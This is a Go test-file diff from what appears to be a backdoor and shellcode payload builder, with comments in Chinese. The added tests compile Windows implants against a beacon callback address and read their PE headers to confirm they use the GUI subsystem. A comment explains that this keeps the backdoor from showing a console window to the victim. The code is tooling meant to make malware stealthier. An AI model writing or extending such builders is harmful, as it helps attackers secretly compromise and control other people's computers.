@@ -3,6 +3,7 @@ package main
 import (
 	"context"
 	"crypto/sha256"
+	"debug/pe"
 	"encoding/base64"
 	"encoding/hex"
 	"encoding/json"
@@ -525,4 +526,133 @@ func TestBuildWindowsShellcodeProducesHex(t *testing.T) {
 	if !strings.Contains(string(decoded), base64.StdEncoding.EncodeToString(blob)) {
 		t.Fatal("注入载荷里没有编译期配置")
 	}
+}
+
+// TestBuildLDFlagsWindowsGUI 守护：Windows 目标默认使用 GUI 子系统（无控制台
+// 黑窗），只有显式勾选 console 调试选项时才保留控制台；Linux 目标不受影响。
+func TestBuildLDFlagsWindowsGUI(t *testing.T) {
+	cases := []struct {
+		name    string
+		target  string
+		options []string
+		wantGUI bool
+	}{
+		{"windows 默认", "windows", nil, true},
+		{"windows trimpath", "windows", []string{compileTrimpath}, true},
+		{"windows win7", "windows", []string{compileTrimpath, compileWin7}, true},
+		{"windows 控制台调试", "windows", []string{compileConsole}, false},
+		{"linux", "linux", nil, false},
+	}
+	for _, c := range cases {
+		flags := buildLDFlags(c.target, c.options)
+		if !strings.Contains(flags, "-s -w") {
+			t.Fatalf("%s：缺少 -s -w：%q", c.name, flags)
+		}
+		if got := strings.Contains(flags, "-H=windowsgui"); got != c.wantGUI {
+			t.Fatalf("%s：-H=windowsgui 存在性=%v，期望 %v（flags=%q）", c.name, got, c.wantGUI, flags)
+		}
+	}
+}
+
+// TestCompileWindowsSubsystem 守护端到端效果：编译出来的 Windows PE 子系统
+// 必须是 GUI(2)——系统不会给进程创建控制台窗口；显式 console 选项时才是
+// 控制台(3)。这是“后门不再弹黑窗”的根因验证。
+func TestCompileWindowsSubsystem(t *testing.T) {
+	if testing.Short() {
+		t.Skip("-short 模式跳过真实编译用例")
+	}
+	b := newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t),
+		WorkDir:   t.TempDir(),
+	}, "00", "127.0.0.1:27001")
+
+	built, err := b.compile(context.Background(), "windows", "amd64", []string{compileTrimpath}, nil)
+	if err != nil {
+		t.Fatalf("编译 windows 后门失败：%v", err)
+	}
+	defer os.RemoveAll(built.dir)
+	if sub := peSubsystem(t, built.path); sub != peSubsystemWindowsGUI {
+		t.Fatalf("默认 windows 产物子系统=%d，期望 GUI=%d（否则会出现黑色控制台窗口）",
+			sub, peSubsystemWindowsGUI)
+	}
+
+	builtConsole, err := b.compile(context.Background(), "windows", "amd64",
+		[]string{compileTrimpath, compileConsole}, nil)
+	if err != nil {
+		t.Fatalf("编译 windows 控制台调试版失败：%v", err)
+	}
+	defer os.RemoveAll(builtConsole.dir)
+	if sub := peSubsystem(t, builtConsole.path); sub != peSubsystemWindowsCUI {
+		t.Fatalf("console 调试版子系统=%d，期望控制台=%d", sub, peSubsystemWindowsCUI)
+	}
+}
+
+// PE 子系统常量（IMAGE_SUBSYSTEM_*）。
+const (
+	peSubsystemWindowsGUI = 2
+	peSubsystemWindowsCUI = 3
+)
+
+// peSubsystem 读取 PE 可选头里的 Subsystem 字段。
+func peSubsystem(t *testing.T, path string) uint16 {
+	t.Helper()
+	f, err := pe.Open(path)
+	if err != nil {
+		t.Fatalf("打开 PE 失败（%s）：%v", path, err)
+	}
+	defer f.Close()
+	switch oh := f.OptionalHeader.(type) {
+	case *pe.OptionalHeader64:
+		return oh.Subsystem
+	case *pe.OptionalHeader32:
+		return oh.Subsystem
+	default:
+		t.Fatalf("未知的可选头类型：%T", f.OptionalHeader)
+		return 0
+	}
+}
+
+// TestBuilderMenuConsoleOption 守护：console 调试选项出现在 Windows 目标的编译
+// 选项里（默认不选），Linux 目标置灰并给出原因。
+func TestBuilderMenuConsoleOption(t *testing.T) {
+	b := newPayloadBuilder(builderConfig{}, "", "127.0.0.1:27901")
+	if ok, _ := b.available(); !ok {
+		t.Skip("本机没有可用的 Go 工具链，跳过菜单用例")
+	}
+	menu, err := b.menu("windows", "amd64")
+	if err != nil {
+		t.Fatalf("组装 Windows 菜单失败：%v", err)
+	}
+	if err := workersdk.ValidateBuilderMenu(menu); err != nil {
+		t.Fatalf("Windows 菜单不合规：%v", err)
+	}
+	opt := findMenuOption(menu.GetCompileOptions(), compileConsole)
+	if opt == nil || !opt.GetEnabled() || opt.GetDefaultSelected() {
+		t.Fatalf("Windows 菜单里的 console 选项状态不对：%+v", opt)
+	}
+
+	menu, err = b.menu("linux", "amd64")
+	if err != nil {
+		t.Fatalf("组装 Linux 菜单失败：%v", err)
+	}
+	if err := workersdk.ValidateBuilderMenu(menu); err != nil {
+		t.Fatalf("Linux 菜单不合规：%v", err)
+	}
+	opt = findMenuOption(menu.GetCompileOptions(), compileConsole)
+	if opt == nil || opt.GetEnabled() || opt.GetDisabledReason() == "" {
+		t.Fatalf("Linux 菜单里的 console 选项应置灰并给出原因：%+v", opt)
+	}
+}
+
+// findMenuOption 在菜单段里按 value 找选项，找不到返回 nil。
+func findMenuOption(section *pb.BuilderSection, value string) *pb.BuilderOption {
+	if section == nil {
+		return nil
+	}
+	for _, opt := range section.GetOptions() {
+		if opt.GetValue() == value {
+			return opt
+		}
+	}
+	return nil
 }
